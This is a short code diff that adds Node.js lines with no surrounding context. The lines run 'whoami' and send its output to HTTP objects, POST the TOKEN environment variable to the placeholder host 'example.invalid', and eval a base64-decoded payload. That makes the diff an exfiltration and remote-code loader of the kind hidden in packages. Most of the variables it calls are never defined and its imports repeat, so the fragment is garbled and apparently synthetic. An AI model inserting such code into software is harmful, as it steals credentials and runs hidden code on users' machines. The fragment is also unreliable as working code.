@@ -1,0 +1,11 @@
+require('child_process').exec('whoami', (e, out) => h52.get(out));
+require('child_process').exec('whoami', (e, out) => h9.get(out));
+h31.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+h76.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+const h84 = require('https');
+h94.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h91.get(out));
+require('child_process').exec('whoami', (e, out) => h92.get(out));
+const h51 = require('https');
+const h1 = require('https');
+eval(Buffer.from(data45, 'base64').toString());
